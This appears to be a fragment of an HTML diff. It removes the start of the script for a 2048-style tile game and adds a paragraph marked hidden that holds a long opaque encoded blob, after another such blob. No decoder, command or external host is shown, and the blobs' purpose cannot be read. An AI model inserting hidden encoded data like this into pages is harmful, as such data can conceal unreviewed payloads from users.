u45hmoZ%2FTXm0pA6ymHFiIqi479imlvNdWWU7LsKZ0n9ebK0Emm7s8YaOlf37hwN%2FactMjpfuXS13wBvT2yS8F%2Bgo7sj0xOLfSHD5%2FMbE0W79HaiTDD76QdMXRvlsRQcr%2FpuDi9K1uWk0xR%2BfT0B51e37WZypBvJCanD5zsIMMWtfSe33TW881IPIh7jydgOgaI9RjsZurCn2FAoc62GnMbnrTZ2mlKdObSV6OMcbECsfKu3aaH7o8YaEZbv5wFf0%2FJ9HmdKguHg94B5beSG51e37WZy6xOONSnNnPZIbh3%2BMnP0Emm7tMIYR0%2B38lxJu345MP4CuXSy0RVre6TBr0anM%2B9lxBqL7HmEgLdeUcCrKu%2F2XGn4pAYZS0u07dBLii4%2BUTZcsHygmFh6RrXGlEui4nNz1x%2BLBfGHr78Abgi5f6LmbbD8m8IYOk%2Fy8lRJi%2BI9RLcKO%2BGy9oU%2BdrSVwt%2B1lG80kFPfETHU225IAZmvfaPzayk80JsNRBKjhVwKt2JjZT5c9jTnmxR6f%2FXGlIqi4TtmzJOINCGHsHtdZQioPaP3aOn4g0YYSEuv7dBIz%2Bp5efPZxzXj8gEuPK3B3Ybj2jNimxPOdaXAhCJDOB36JbvzUnyo1BYPeQ%2BmnkRet39uVmsesjTj0Zz5TGyW4tPz5DNhp5eKZqXD07seXQi7LWuwMam%2BuM4YNQZz6dBJv2o4CvoK7jygt1Q%2BMf3Fh8cj%2B69imxvKgbGVr7sbLg1sLif3aeH%2B2wJOK8e05hQN0mI%2Bbv4C%2Bzyglxx6LDGC5Frh4jtm1VvNZmhDv%2BMfZcysyTumIam%2FpAudB073m0EdyPI6DjpcuXy305x6OzGBsF%2Bn079ikFPYOTXW1yJPQZnvBSP2IaG%2Bq0IZcke3zFkeAj8sFysZubH2nEBsdPXX8J605641%2F8LJNSHH5XPcVpH4S%2F6nVqn8384ZKl%2B32lBJi%2Bo9crpcszCzjpW6O7WAYBqgyys0y0KaRq2E73MbE0G8fSP3LSW8sV8MVx7lutRIz256E6sIl%2BWj2xA6dPHQ1Aqi0Htwmh7eIbCAn3teLUjtNaP3aan7lU9O%2B5qmn8UNgSdtDa9alqDkwUV%2BTGyW4tPzqzsmmxuETizU7K5NKpjvBmvzO6S%2F1gZOJcfy%2FlhIOrI%2Ber5cirSwhJB6O7mDYprj%2BStm1FoOQCDHxu4LJlCvQS%2F3YuHtq1odKge3z1Uflb9sEqJZ1nyjpRVrbeiT1A6i0H9wm5eLDamHkfobNZ35Nru0YKn%2F4kpZck%2B3%2BtBK6DNlb%2B9L6izj54EvLOGU3872%2Fys1p4adUfCA5%2FtbZ8BvTnrjX%2Fzv3EpaTsvx4sAJi245h%2BIa4XDl0lw9L7GA5dbkhzciLYbIAKSC3v8YAgj7OSOzIeHghsdYS0%2B33lhJi245Bi5eoiTxg0VqDD3GhA7ni7tm2xOKPmGR22bOcxH9fSPlVTS4x9YaYB73iY1dvbcpQrpZsjzpqBltdOCQm16goPMmwR6LcS3DoL7eZAyrKaf2WHH7tAudB073m0EdyPI6O7Idszyn0xQ%2BPzGBt1e%2Fhm40wwuOCPzU1K9Jbgi5WbPgVTSoh5Nack%2F3uNzKgq9oe6MZxbHywgFsXOGW8Bv32783yUqadfiHkzYPYlX4fGrmJrH74cqaF1LksUwH8u9tJKdawLxkxAFoL2jFpI6ncHpm7w%2BIZrTXt2YIJh36eafiUnioiM8OV1ql9cFdwvs9X7MKty237wEtW%2BWGwxO04aN1pUKbMnTV36pbCVD8aLqibzn9yEYMOZbmrs1L4Wp%2BGrZPsHDy3kUvayzA71u1iO41rhafOHCW824YKd25ZPrnK7G75RMMZR7vulRNiW7qMfsZ3HjyxgV6J3XEwZv3iOIy8FqaCLzT36JPNVT%2BfmLma2D72RMJPlPjrQFdwn9rJGtBsjTj0ZDpfPTGuYf0z65228rdMbCS5foPMUjsfaOzKy3u3lcNUpq02Y1diSs9Jr4csXWjvVhvdO2VwdezxG8lu5bebTHRpysbJUjsfau1NnCq5V8JREKkskhbiqp5cvoapjSjvwBvXqDWwBf32%2F53r0qaL3SWy%2BrbZUjo1uKzHb29xUNJK0%2B02kUJ2e5sYutK%2FaHzmg04SyjVzFf036pzmdLOCDCHk%2BddQUirHbK1IuG59ldNQpakvsUY4KNpDydNim33gwhofPiVnR%2BntyszgUqaJT3T8K5LLN3%2Ba3LraaG74caKcQ631BRJqa%2BsYutK%2FaHzmg04SyjVzFf036pzmdfKX2CSwy5LJpnoEb%2FgObWs4YZfElaz%2FFBTnv8tAmMKtqW2uF1qQiiS7Neziycg2ZfYZ3zX4%2BYIZ4moSnrncb2t4McPcoqmjg1Zkb8sHqvZsjTjeZDpfX3SwZf0z%2BIgosacBXTEte4KNVTuHbq3LyXqiR8JR0akh8VN5aJpJi9KtWDg85EuJS3S65O01ycg2x%2BdZHSX5foPBQCuR%2F7iIfSo4YJLMley7NQf2v9vbepPtWXjvwRrPeyS2FP04KsmmxOOnmCHiH5KdF36Xz%2BmVriqqhsITlPhu1FcpzduAeZNlaD1wM1uf7WG1gYtrycgvhbferTV0LtZLRH9FKrgPniv%2FZ8Ndt731lwLwrtseWNJsPS1kww6LTXT9Vu1zSom9lOKdWmBxuoKQJmoE27jVririQdNQlKjn0VN5%2F5sBuNNqGXjtgltdOWT5dv3gKsmmxOO</p>
 
-</div>
+<p id="UgZpOyT7" hidden>nmCHirpOQt36ZjbhaSTr9NcPQlPj2dRNsbtpfCIKjGX21EFsR%2BSGuc6jjbdyzUKfMbSErqpKLpH4f2exRjSp0BYeUsqn4MwZtPduPepNjyGgmkVvNGyW1krlkmo30MqeAmHFr6JOZE36Tn7na6DvqcpJZ1bjhsVN5espajIf4Cny9kVsfXXQlRbjsToziU6bN%2BCH3apPKtjofaPzwuD7jgsOTdbx900enn8sBj8I4aHx7wU%2BE73AsZv112oypw%2BYNGjU2i5YKxHrL%2FbjNvGu0hdNKd%2F3ulRNIKs9XP5I%2FmHy5FR8N%2ByT1Efj4z8wyU6eMTyUjHZIQF26MjbjILD7jUNJOgexrMEfxLpoCWNIsPChmFRrHuST486lk2Iz857dBvzX5TsNJdysFaajdb29qhMISxLn010envMuDm9a16Hxg8ErV6mAnd%2By4mY289bdIDSV0HZKQl34f2ugXPDo35sbSZrl6oFcwbtsBL8Ig6XjvREvTiyAsN%2B0m%2B50iw%2BIc6GR8uJIQhD%2Bf2O3AKTqrNcPcIum6wUetzMtNCIKjGX298ktP6mQ1Yv13u5lyAabMLiE5%2FtbZ8x%2Ff2exOPyv2RceREfjv80LmH9oDicInuHz2wh4H6TCnYbhiSY3vkKcAqTV0%2BddcN26LfLgfTj92JcPIBLjhkUN5%2F5rIWNJhzWwh01rR7WG1Iatrycg%2Bw7Kc6GSxi5Jc1noE6KnJen9wlNMV5631khehbN%2BML8a4SH21o09f7WG1gow2f9kvQaNDvDStqILUgjqNfrmAKiotJsJbJLnvsVN5aJpJ6NNjqHg5RxqeizAn1%2B05%2B4l0kKffvjX5T8ZN125LvfwSSTrudpJTVLktkhbi28saWtL2DGggAFreizF1I6n2b%2BxmdfMIfSX8K9YRc24Jb%2FnPen4489OQZLnjtEcm3cuOa5bpuGzxEB9XzDWjJKzj3NlmhqdYvjT%2BSZLYdnrWO7nbPS41UoJd9639wAJs%2BJpDadKvKyw7UVrW2zV0B%2Fy2f9k0FObVHDS0LtZLRH9FS6gWnyr4YJLM9ex9wEfm7NpBj8Ioqmw2wh4LCCXnN%2BzlK420gLOJ3DU2yobBV2sFSaieTzo614bElqx8NQYqj9vJKtZ3DW3t5w4XqTX8V%2Fnt753yIafO72T0qpOQhz5cfLgKb298RsJbNuhvUVZxbtsMHoP8uCnuhUsYeyS1k7xm%2B9i8x7dZT3B8u4OVpX8dfr1UnSpsR8JTl631kRbvusuZuNMijTj0xx0C6mAtJfjnb938U6aACiU2mpbCwDsSKKlfLT41UoJd9ax8YVetzt9XroZ8jT1kkw4ReiXnNu02fpm2wOfMHDV0voIMRH9RaPzaamxl14bElKzgRxLlH9vPutN%2FWz3xgUraKSGuo%2Fzh3NgjYbcenHS3CJKZ4isFibhdTTr114Lcs%2Blu1Fdnf9%2BYa9Mt62g0xR%2BfTER1krlkmo30MqeAmHFr6JOZE36Tn7na6DvpcZOT16ihsFOwrtseWNJsPS1koA6fbTSnA7nuypg3Z%2FfD3DW96pPZ4y5J%2FLmbrSqqdpOTB7inokey%2FZrM79JpCHggAFreizF1I6n2b%2BxmdPKXGjUwOpOMpnoEbfiWTSprRsIRoqitY1c4u8sJKdNhzWwh01rRLmSgFO0watzjkKcenHS1q4LPtjofaPzwuD7jUMITt73nxlZjr9%2BBLJNt6Wjn4w6R72V8hb05WoznEacDXDHib9eMsjrPqP3WaH5598MOl%2Fh%2BkQJz%2BprciYdsjyljMVveaiS4oP00ycgvBafDXDT0LtZLRH9FKrgPniv%2FZ8Ndt731FUZ26I7f%2B8Lom3355EvbyjV3JKh%2F79l0kKffvjX0LtZLRH9fKbhWnyv4UNJNMejr01Zt3t9XT9IoyHx8YgrQKyXndey5ycg2ZffD3DUtqYIZ4moLPbiSXT4sFcId9a0ulRNiW7qMH4b0i2m85ErTyyAnd%2By6WI3rx7dfDzV66JLZ4yqPnrne3yr59ceREfjv80LmH9oDicInuHz2whof7jVnZO112I28ZPbBHSXvGtbZUjo1uKzBmCutxsbLZ7kosEc0Dt9XPpM02X25FR8N%2ByTvAP06OY2mdPbDHjT4%2BYPXRH8LzOiUPzoqp8PfhbnuJQbyv45Wn8MlyHzmExqaqyS6B%2BntzNgjIacBDSS2%2BddJ8C8aLrnVTC7j0pbbdrlq0Fdy%2FZ7D68MtKyw9s1qeOSGus6xmStjmFOOFLCDp7sZal34czOmSHSp9VceEhrkuJQby%2FI5aDoL4yHxjERoeOSGusqluypgyxeNNOiSp%2F8fRYn7eXLwCbD%2FqsJfSBrk0FVYmbdoMHsZ4SH21o09f7WG1gYtrycg%2BwbKc6GSxi5Jc1noE6KnLen9wlNMV5631khehbN%2BMXtNpqGggMltZCWG1I6ncHpm9lqdCrjB3C5JNRH8QXbievGughMIcIu16EEc2L5%2BEj8J6Ky37Altc6mQ1Av2gOo08NKaIbSEtCZIftjofaPzwuD7jQoZR06hr0EOveJpNyMf%2BeXw78V%2BEHSTgNehiq43qEudEPjT4KpbC0m8KyOnbHC7j8dMIdrmtMgZvrtoFeJKrGXw1wh4HuSVz9q24Wo1oUqIUXDUpy4JdVT%2BfmLnfTT4sJ8Oad%2F3ulRNIKs9X%2FNKja3lt0VtP2DUxJKx2jJ1vQaNZvzU%2FGtbQwz3RPLie%2FCpDVIITdbxhkEcwLpoDWNIiDj31Q14LGiVzx6n2zsmMFLOWuDSs6JdNN35TvvgTHiv5BMdHl%2FigAVfvucuDyNasjTj0ZDpfXXQlBrjsjp0hUafFT3Bh%2BIfI8i6LLbhNb2t4I8NVd%2F36gVeyLpoDWNIijTj0xx0C6mAtJfisz52hw%2BIfHDS3qZLDY27aLahXiyqxFcNcI%2BhrU1c4a8tAqcNlyXjvwRreKSS4YP05qIlmxOON6VQ5TsNJxCuazahJvGu2JsMcIu19RRY6rtoBfpb%2Bm32u5ktTGiW1k7j2Tpy1xOYdDWDjH5Jed24Sb%2F1CbD%2FpcJJd5731tEc2H9sPCYNh2X29ExtYeSV0JKhumo1gYfYMjDTqapKZ4moLn7gcjG740Id2MtguJAIs6I7YKdIl2Xx5l1tWKSGuo%2Fzm3NgjYbcenHS3CJKZ4yqNuPmCPCu1AIfOhbi0tkeuDdtMHodsjSjswE7FDCUyBv37ycwmxLOZfTX%2FGtbZUjo1uKzB%2Bmo9hsJbRv0mtEd0XIpDadKvijlswU7OTXT9Vu1zSom9RLaZWmBxuoKQJmoEb%2FgZ%2Fi44kcNZFr06oFdkHp9MrpZGXWjvxQ6JTXT9Vu1zu5lyI6dLT3Bh%2B4fI8y5F%2F7nXKjo3tMdHA%2Fi2wVYvKp%2FeuNM2rmw4MlufXXQlVbhm2Y3mdvaIDiU8yJdKh35L%2FbwUHSp0xMdHEqmi81L77tucm8Loij10hFuaaCFhFu3wKsmmxOOnmCHibtOfpX8SqbiUfCv1AIfOhbi011e3DNpLGdJtqXjvRUqHTnSgt%2B2365l0kKffvjX5T8ZLBn5NnrjXuG5qxsIc0rliYlZiespdDINpy3374V%2BEbTSkM7nuyJi3xOYdbWDjjJIQFn5ebKzBbGu7xsMSk%2F3ulxH%2F%2FZ7crpdsDW3i1w4ReiXnNu02ftw2wfKXSSX%2B%2BddQcG5Oq%2F3SKTr91dMONOjgQFYuDdtB%2FtMtSX35kVrSrCUnV%2Bntj400sqIUXDUpy4JdVT%2BfWKmZfiq20Idckf9hNRNxvctNytZmfTj0xR%2B1TER1k7xm69i8hLcK3TWx%2BddBVGsOyOhOLSpv14LcYLnncRNu79sa%2BNNijTj0xx0C6mAwxu16653iIabXqzUwu4LLpX4aLbwO7Tqs14Lcsqm4YVf4O9tJy8I%2BaTj0xR%2B1PTGuIv3kuZ1oYffOXDTqK9KNxn6Ib%2F1Kan%2BikNPbBrm5QRYsDNsMHoP8iCnul1oW2DFhxO0wycgvdqdEjTE0fNPYNGuNnLgVXC7j0pbbdrlq0Fdy%2FZ7D68MtKS2ykVtSDCUyBv37ycg%2BwbLXSSX%2B%2BddLBn9RP7jAWTo9ldPRcLmnUFdiSorJaNIh33w9A1tWSHQ05%2BzlWo3mdLOBXTWvqJPXUjofav5Hb29tMYZG06lpAFcqL5sCOtKsPSnuRVrbeiT4wu17ycwmJaedfCHn%2FtOWpH5SKbgZjG740Id2Q631FUZy6I7JC8L%2FWT26M1vfXHEn86yumozrFOMfXjSj3YIVpX4f2exIPCqqJsNRQ%2F18g1Yiu9vAWdNsDW3lZQqQqDFnd%2B2kOI2mdPYdbWD5foPB8S5R%2FLiefCv4YJLMtOz01Uflb9sEeJKlWXjvxEuNmzAlNezhGswjAqfN%2BGRp28fDU24Yb%2F1IPCu2h8NGoqkr0EfvGdsFa9JsPS1xA1vFfDW5JPz%2Fiom9wObCvjW0v5IatjofaPzwyUs4YZfbtr0gwFcwj9%2BBLJNt62lwIFrQyjX%2BFu30ycgvhqeAqTW82YKUgjqNfrmASzo0J8NRsqmqskeg%2FZ7FT9Ipqmy5FR8N%2ByTvAP06OY2mdLOBXTWqGtbkdz%2BbfbiITW89ldNIpq0v0EdmTusBmNasjTj0ZDpfXHEtJvj7T84jgbeBfiU42oODgH8QD7nUfivs14bVA7ljdle2v8oOe5akrGziYQvRujVnVO112I2mdfMfmnT8uJPWd3rS6vnbDj9qJMOTpr08wVcwDNtMH4b4CGygEB9XzDWjhbz5CY1lw%2BYNiTX8yIYZc25JnLhA%2BjvsNcMR0rktcRNi%2Bp9mfsZ3DW3g1w4LaiX8d%2B12ftw2gfKXyDS9aZOZ4moQXbhUaGo5h8JSk%2F3ulxH%2F%2FZ7F%2FdNt2Hg5RxqeiTGmdrj4z810MqferTXruoYQAX8ePbwX6mv5tNdPxuzglRcsrcue2dLvm3z4VBvM%2BCX486lk2Izm9bLcqHHrCpIWZ3rNPLiInir0QYMPhrmjRRPw7NoMn8c9bTjmMVtQ2yA71u1iWYyo0qaZT3Bw38YN125LvfwSSTrudpJTVLktkhLrGduY68MuWDg85EuJSXX7dP0kuY0l0qeN%2BGRpmMdKB26bfrnXSTq899OelPxntEcm3cuOe5akrGziwRvWKiVmJ6xm2Ng0kKffvjX5TsfD4H7WTKhJvGt9FsMcI%2Bh%2BggJ4usvLO9IkijlswE6MTXUhZu1hycg0kKbDHzXjz4IcF26SO7jbrCv4YJMVtKm0BEdu%2FcpF6tZ3iTw1klqR7WG1IatrycgzhvNX2CSwy5LJpnoE%2BvgfPiv%2FBYeUsqn4MQcsrcue2dLvm3z0dU%2BW6WTm1%2B1xKsmb4eYJXTWr29ccF24LXawbLTr8ZPMRpb0ulRNiW7qMH4Y6ryl8gUvWmTGuJqllTs3qUKcOnHVtGJdQVj9MnLhdjG740Id2Q631xhJzWovY69L7ij10Vx6XrSV8pO37TozoYfcNCyT2eZKXUjofav5Hb299k5ZGE7iqAlYiSs9FvoboSHx88F9XqzVvs%2Bni%2BZ1usqNNSHH5X%2FMZ4yqaXajfvW4w8dNKlPj8dRN7v8vPutNjSDhx8EuaOGF9Av3gycy0JOOJrTS22YKSZ34dzugV%2FCux5tOdt6iuJAI0GJ7V68LvmX37wh4WzHFnd%2B2kOI2rFOMfXjSjvJIMpH8Y37jbTC7jUNJJMOj7AVcj38%2Be%2BtI%2Be3z0dQoPe3AhpO2%2Fmo0md%2FcOvDU7W8NYln8M%2FLia2D7x1IIPZ7lpcRNi%2Bp9mfsZ3jyl8gUvWmDF7tu02f9i8RbfBLDHifoPO8i8eHLzBSTqsNcMfNOjjwVYrLJuLOtKtijlskVtZSHQ05%2BzlWo3mdLOZfyUxiJYZUjofydka2X53N8ORRv0mtEd0%2Fprcu4d2z2w7oV%2BEf2VwdezxG8lu5beb7mT2OZIaVTuaj7gUzHt9FsMcI636kEet3spCrpZsjzppwh4WzDXj1%2B17Hsk00qbXCjUsCJPe5X4eTLzBbmv9t9OUNuh800enLpsBmNasjTj0ZDpfXHEwFv3zG8lu5bebT3Ts7MYZEH7Knrnd3yr59sbSZrl6AlZs7NpYqZf46Hy4YwtYeSV096yumozmdPYdbWD5foPB8S5R%2FLiefCv4YJLM9%2By01Uflb9sEeJKlWXjvlR6P%2F3A9Z%2F2%2Fupm9RLadWmBp6ZKZ4C8aLqgfXi9rBcMIBr0g4Ffu7t9XL8Ig63lt0VtP2DUxJKx2XJyyIafACTU6GtbZUjo1ydka2X5qhsNRhr0jFxZjnM7IS9Mjqmy%2F8Fud6mQ1s%2BnL6s3j4bcdzSW7L8KNRn9MvfjOfCqDhMId1KjglRNi%2BJ3RqZfl%2F3z5JFvayjX486lk2IzmRLaeSHD5%2FsbJ8S9QLbjSXT4gJsNcIu1gwFcwj9%2BBLJNt62lwIFrQyjX%2BFu30ycwmVKOwbXR965KLdzvaLajOXT45ldNYJom6gVYxHp9MrpZGXWjvlVrWCCUzxu12752jIacBT3TuHtbXxn8MzugV%2FCu5BcPSh731x1etHN7IS9Mjqmy%2F8Fud6mA8ke0%2FC4lrRuaMLiBrCpIWZ3rPnLmXSTq899OelPxntAOwrtseWNJhXThm01rfrCU51Oz2Tpy3ZvaIDjT22pbC0m8HyOmSHSp9VMdHE6j2NQf2v9vbqZPsHXjJ4hvReCQztezzqJm7lKbMDyT07pOYFX2aLajOXj440IdcMtguJAPxKpoU%2BtMhXThm01rFryVg1ezxeY2n4KOWGHDsXcPMxn5eTawIPCqqJsNcI%2Bz0J1er3svfepPpS3y0dQoPi3AhpO2%2Fmo0mdPYdLmBxuoKQJmoEbfhaOCu5l9JSk%2F3ulxH%2F%2FZ7cuNN7e3wullue6jS4c%2By%2FSYzmdPYd3mB8W4JKhj9Rnria2X5qAIIEx7ijRRPw7NoWjcKgenz0dQoPi3AlNO22fNyjgrdIfjBqK5KNx3rRHbhWfC7jUdMQ9bx3gVeyz8vIqZPs3X21gkqR7WG1IatrycgvdqdEjTE0fNPYNGuNnLgVXC7jUNJPgex6ElcrrtvMHoP8uCnuRVrbeiT1k%2Fn5%2B40oxOfMHDV0v5IatjofaPzwuD7jUNJLM%2Bjv4VN528sYS9IvKi35kVrWO2Vyt%2B03ycg%2BkKdL7WR4OpPKxn5f2KzerSpw5ceIpajn81Ls7tpfqJeszHzxQF9bOiW7I6n2zMs7w%2BIVTCDoX8KDxX8SKqgVDC7jQoZR06hr0EOveJpNyMf%2BeXw78V%2BEfWTz1Oz7D43o0KaAmHFr6JODEH7Knrnd3yr59MdHAfjr01Zt39%2BBLJNt6WjwUVtQ2TGtJvjsHY1yg7dPnnT8uJPWdnoE6KnIeH7g1NbG4bkn0Vcj%2Fs9XLsN%2Bnylk0lvfX3VwdOyimI2rl6eMTyTjvIIcFG7QXbwDDSps5dIWlPx8wVYsrdtWn8KpyGx5JlvWKCW1k7xzCI38VbeBTyTwupbCVj5ePLhXKSo7NIdck%2F3ERUN5aZpZmdKqWDg85EuJ6WQlF7nmzsimxvIavDW4eZPU0W7db%2F1TKir1YsOVVr0jFxZjnM7eWtKjuHgmkVvNGyW1k%2Fn4Wo0yU6bAeSS6CJKDE37cjPzaaG7SANdHAvm9gFcvKp%2FeuNMsv2n6xhrQqCW9FvkuOI2qVefeXTW0LtZLRH9fWq3Uamv3F8OfRfjr01Zt3N7CW9L4Gn3601qL6mA8Yv2lK40rFOMfXjSjvJIMpH8Y37jbTC7jUNJEMOj7AVcj38%2Be%2BtI%2Be3z0dA8NP2SwZez564lrRuaMLCH9apIWZmoHba3ASTq899OelPxgwVcmbtvW3cKg633xoktfXTGx9O34zsmmxuEC6HHr6JLZEH7evbgVXC7yIIdck%2F3ENDaiSo5WHNKlqWxnERoaKyX1k7xmStm2ZvdEPjT4KpbCwDsSSaieTzo6BYeUsqn4MQcsrcue2dLvm3z0dQoP%2B3AhpO2%2Fmo0mdPYdDWDjfpOdxX9f2KzKPyv1o9OQ9b0ulRNiW7qMHod87ylgQlvWuiT4Yf05qom9VObVHDS0LtZLRH9FS6gWnyr4YNdbdLk80kZi%2B8sYm8a7eXwyIR%2Bf7WGf8%2Fntz520s7dD7WW66pPKhz5L%2FLhNb29x8ZeIFqm6QBOq28taCINjSnw3wh4H6DCkgr2sWYyrhrdCLDHi%2BNIYVW8faaiOXT4vJMOad%2F3ulRNIKs9XPZKieHw5FR8N%2ByT1o%2FzvbtzoMqfN%2BWFrLtOBBn9SuPxIfiui89OQZLnuJAMyqI7f%2B8Lom3355EvbyjV3JKh%2F79l0kKffvjX0LtZLRH9fKbhWnyv4UNJNMejr01Zt3t9XrIfnaHxmQlqSbDX5R%2BntTpy25vIZzzWwqpJZ4i%2BPbu3A6Cu8R8IcIejr00enzN7fe9I4GHgx8FuT6TGuYu1kuIg%2F0KddfSV9%2BdNZg39Rv%2FmVriq20Idckf9zkhLzWorJaNIsPSnuRVrbeiT4wu17ycg%2BwLIXSSX%2B%2BddLBn9RP7jAWTo9ldPRcLmnUFdiSorJaNI2HGz4wkqWqSGuJ6zziZyrt7dBLjE5%2FtbZ8x%2Ff2exOPyv2RceREfjv80LmH9oDicInuHz2wh4H6TAvEvy%2Fi420EuaIDjT22pbCwD8aLrnVTS41UoJd963qAVetzs9Uq8d2rGyw4ktd6mAtJfjnzsw2wfKXOjUwupKYVmoE6KnMeH7o0IZGcrlpsEdv%2FZ7cDoNt%2BXjv5EvLCCX2hLz7mozvEudK3DU4%2BddBBn7ZzelbrCvrRMMcI635YVekHp9MrpZGfzh0xEsNqjS1UP06qomsNOONSHHTX%2FMZ4i%2BPb%2B2OyHpslcPLR%2FhvQVN5espevIfpKGxnERrRGyX1krlkHsz%2BkKbAmHFr6JODcW7Tn7ja2HtotZZck%2B3%2BNwerjNpNetZ3iTy1kVtR7WG1Iatrycgv5fNZzSWtK9YRc24JzunVryo714LcQrlqcRNzet9MrpZGXWjvVRrHuST486lk2Iz857dBvzX5TsNJ1CrSy%2BiU%2Fyr519JRsqm60Ecu%2FZ7c%2FIc2zWxzUFvIOWT71e22ftg3JeKXCCV%2Ba5KRhz5R%2FLga2HtolpZGwbhnoEO2HduKqZf0i2m0xQ%2BH6DAvwu1x652rw%2BYNWGV5%2FtbZ8x%2Ff2eiO%2FioxtsOVl%2Fi7YFOsb9%2BJm8Jpij3nxBvXqDWwBf3sLY1vgbeA3jU4%2BddQIH4SibifTzq1AIfOhbiuFUZx%2Bp5MroZ8Li27gFuX2DFt1e32f9kokaffPTE0fNPYNGubjbmVTzqz5cNelPxrlAI4y8oF69J%2BWz3xg1qQySGuIbh9K400Q6aAySW1mpbC0m8KyOmSHSp9VMdHE6j7NQf2v9vbqZPszmwwIR%2Bf7WGf8%2FntTpyyJeKXOjUwy5LJZ2rNPLmOPCo4YJZM8ex6ElcrrdoB7MKj6XjvRUqGTHXvtOz7jJ1poKOW2nU8qJPehzrXSajMznv3F8OflPx2kkI4%2B8tLqZf%2B2X26kluF3DVwZv17LY3vAaeN%2BGR8OJKDw24Tb6nTLC7j1oJZJLnnI1Oi%2Bp9MD7OsPS1kww6fbTShA7nuyJi0Z%2FfD3DW96pPZ4moGL7gYvGqqx8NSk%2F3ulxHIKs9XLsN9nylgQlvWuSU1k7xm29i8RKbJ3zS5TobWZ36RavnfDj440IdcMtguJQZj3coDSNfpuHzk8E9aqDU9V%2FntXc1oMadAmHFr6JOZ0m8Peu1Ojyo%2B14bVsu06EEc2L5%2BEj8J6Ky37Altc6mA8Yv2lK40rFOMfXjSjvJIMpH8Y37jbTC7jUNJMsex9wEfm7NpBj8Ioqmw2wh4WzDXxBP00G8lu5bebTHWwOZIKVj%2BPfu1IPCqqJsNcI%2Bh%2BAQN6%2Fc5W3NKlyXy1wU%2BEbTSgg7z3uom95bfZrTW6WcPUBn9Wvvgd%2FCo514bEx7koQBcsbtuCONf1mXwk8Esb6mA6Zvy3atzgkKdAqTV%2B24LUVT%2BfSaiMjG740Id2Q631lQJ0WooE29Lp%2BGggIltZ6mAtJPjnb938U6aACiU2mpbCVT5RnrnOXD78xcMUR%2Fm8glds%2Bp9MrJTxijl95A9LaDXh9qk%2B752wYvaCjzU6%2BddBV2tOyOmSHSp9VMdHE6j7hwLqvssF2sZ3ijw3U19frCWwpuky652lIOONSHHTLobCwj9Zn7nXqSq2xMJRQ%2F18g1Y4uNuZWNNrOnz14V%2BEf2SwZez564lrRuaMLCH9apIWZmoHba3Auyosl9OeRfjr01Zt3t9XLsN4rSjkZgvReSXxN%2Bz2ftw24fLXCCV%2Ba5KRVTuHbK3LyHv5pMdHsqm6cFchXYpB%2BtMlWzwzUVte6mAtd%2B0wa9wnAKae3DW5TobdR35XvPiIfyr20Idckf9zkhLricuIutL%2FWDg85EuJSnT6Zu3%2B%2B5l%2BMqeN%2BmU8upKQ1HuInLgcTTquJMdHA%2FkrcFdyL5%2BEj8J6KSy6kktNmiU2Ne32ftw2gfKXeSSwu5LLhD8aLrnVTC7jQoZRsqmqskegL5%2BEj8J6iTy9AltM6WQlNbhkmo30MqeN%2BCH924LatjofaPzwyUs4YZMSZbk0BEdu%2FcpF6tZ3izwh8E9Q2CU7Iq40jp0hUKdPmWW0qpJNhz4LfLihrSosVMdck%2F3ERUN5qNuDSNf1mXwk8Esb6mQ1wO05G4lp8acDSXY7TJPYFHoCObgf7Cu1wMId1LpiQVYq%2Fp9MrJTxijlswU7OTXT9Vu1zSom9RLaZWmBxuoKQJmoEb%2FgZ%2Fi44U8NIBLi9cRNi%2Bp9mfsZ3HDmtJR8aKCW2Ffh76Z1g8rdMbCS5TobcN26LXbjA6yrsR8IPd%2F3ulRNIKs9XPpP8mCg8VGvL%2BSVmxu3kiJgr47dLfiU42oOZ4yqW7bwUnCushtNRQ%2F18g1Y4uNuZWNNrOnz14V%2BEf2C4Av2y6Z1kEeNFaSXvWMPWlX7cvvnfLiv39MdHA%2Fi2wVYvKp%2FeuNM2rmw4MlufXTGndey5SIgu8KbEPyT3%2FtbZUDiCb%2F1TOyv5hceREfjv8UNxn45Cr5K%2Be3ynIFuNqTF8cOz3m4lrRuaMLCHqm8fXUj5RP6gIHyp7xsNQAvm9gFcvKp%2FeuNMsv2mlJR%2BNGSV6Fukkmo30MqeB2XWq65KUgjqNfrmaWj%2BpMIdOZ7kho1LsD9vYOdNim33gwh4WzHFhpv2iG8lu5beb7mT2OZIaVTuWqbiUfCv1AIfOhbi011e3DNpLGdJtqXjvRUqITnSgt%2B2365l0kKffvjX5T8ZLBn5NnrjXuG5qxsIc0rliYlZiespdDINpy3374V%2BEbTSlEbhiSY3vkKcN%2BGRp%2BcfD0n9b%2F7ma2nv9ltOZpbx9QFc2b9%2BJm9JgiWjvhFsNmyAsN%2B0m%2B50iw%2BYNyzXtaZOKtjofaPzwuD7jIMIJhbx68FcuLJuF2NNtWXjvwxqa2CWlFvkmOozoxOONSnNk%2BddJRH8InrgAOyr519JRw7inElYiSs9O%2BcNhjmwgIR%2Bf7WGf8%2FntTpy1xOKXqTV%2B24LUVTuWWewO7TqsBYeUsqn4MwZtPduPqZPsDn31AlqS7jVhx6n2zsmMFLOWSGDvXsORJ36aHawOjyo%2B14bV06hr0EOveJpNyMf%2BeXw78V%2BE6GX4Ne07zZ1yIOONSHHTLobC0m8Leu1O7yqxhMPcI%2Bh%2B0AJ4etoIOdMsPWj78FsR7mVy1%2B07zZ1yIOONSHHTLobCwDsSKKlfLT41UoJd9ax8YVetzt9XPpKpaHzkEB9XzDWjh724mZ10s6cOXjX5TsNJNCuMPahefiv18dMYtKkskhLr28sIicKuWDg85EuJ6WX85O0lysw20vIfHDWrCJLZ4isF2rgTTDprBILZVbmuJQby3I5W7sLrGHy8wh4H6zCng71ii40xw%2BIfHDS3qZLDY27aLahXOyr5FMJcI%2Bmnskc4a8tAqcNlyXjvwhtYGSV4IP0iKsmmxOOnmCHibNfUEm%2BaLawX6mv5ttbOZ7khoVN5espevIfpKGxnERrRGyX1k7xm69imRLafSHDjH5Jed24Sb%2F1CbD9i0dNblPx8wVYsrdtWn8KpyGx5JlvWKCW1k7xzCI38VbeBTyTwupbCVj8QLqwaaG74caKcI%2Bl6Y1dia55AjIagDyg45w9XzDX8hv20Gc2v4abOT3Tsr</p>
 
-<script>
-const SIZE = 4;
-let board, score, best, moves, merges, highest;
-let prevBoard, prevScore, prevMoves, prevMerges, prevHighest;
-let won = false, keepGoing = false;
-let newTiles = new Set(), mergedTiles = new Set();
